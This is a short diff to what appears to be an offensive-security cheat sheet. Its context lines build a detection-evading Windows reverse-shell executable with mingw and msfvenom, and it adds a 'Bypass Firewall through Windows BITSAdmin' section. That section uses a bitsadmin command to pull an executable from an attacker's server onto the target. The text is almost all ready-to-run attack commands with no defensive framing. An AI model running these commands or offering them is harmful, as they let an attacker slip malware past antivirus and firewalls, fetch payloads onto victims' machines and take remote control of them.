@@ -1067,3 +1067,13 @@ Change SCSICE
 `i686-w64-mingw32-gcc template.c -lws2_32 -o evasion.exe`
 
 `msfvenom -p windows/shell_reverse_tcp lhost=[IP] lport=[PORT] -x /usr/share/metasploit-framework/data/templates/src/pe/exe/evasion.exe -f exe > /home/user/Desktop/stealth_shell.exe`
+
+
+**Bypass Firewall through Windows BITSAdmin**
+
+Set httpd server with the file to download.
+
+Open Powershell
+
+`bitsadmin /transfer Exploit.exe http://myserver.com/File.exe c:\File.exe`
+
